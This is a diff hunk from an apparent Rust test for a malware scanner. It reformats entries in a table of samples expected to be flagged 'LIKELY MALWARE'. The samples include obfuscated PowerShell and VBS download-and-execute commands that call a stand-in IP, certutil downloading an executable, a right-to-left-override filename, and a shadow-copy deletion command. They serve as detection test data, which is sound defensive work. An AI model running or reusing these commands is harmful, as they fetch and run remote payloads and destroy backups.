@@ -175,8 +175,18 @@ fn disguised_and_obfuscated_samples_are_flagged() {
         ("photo.jpg", pe(b""), "LIKELY MALWARE", "program disguised as .jpg"),
         ("report\u{202e}fdp.exe", pe(b""), "LIKELY MALWARE", "right-to-left override"),
         ("update.ps1", b"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')\n".to_vec(), "LIKELY MALWARE", "PowerShell web download"),
-        ("joined.ps1", b"$a = 'Net.We'; $b = 'bClient'\n$c = New-Object ($a + $b)\n&('I'+'E'+'X') $c.DownloadString('http://203.0.113.7/j')\n".to_vec(), "LIKELY MALWARE", "[decoded]"),
-        ("run.vbs", b"Set s = CreateObject(\"WScript.Shell\")\ns.Run \"powershell -w hidden http://203.0.113.7/v\", 0\n".to_vec(), "LIKELY MALWARE", "runs shell commands"),
+        (
+            "joined.ps1",
+            b"$a = 'Net.We'; $b = 'bClient'\n$c = New-Object ($a + $b)\n&('I'+'E'+'X') $c.DownloadString('http://203.0.113.7/j')\n".to_vec(),
+            "LIKELY MALWARE",
+            "[decoded]",
+        ),
+        (
+            "run.vbs",
+            b"Set s = CreateObject(\"WScript.Shell\")\ns.Run \"powershell -w hidden http://203.0.113.7/v\", 0\n".to_vec(),
+            "LIKELY MALWARE",
+            "runs shell commands",
+        ),
         ("tool.bat", b"@echo off\r\npow^ers^hell -enc AAAA\r\ncertutil -urlcache -f http://203.0.113.7/x x.exe\r\n".to_vec(), "LIKELY MALWARE", "certutil"),
         ("ransom.exe", pe(b"..vssadmin delete shadows /all /quiet.."), "LIKELY MALWARE", "deletes shadow copies"),
     ];
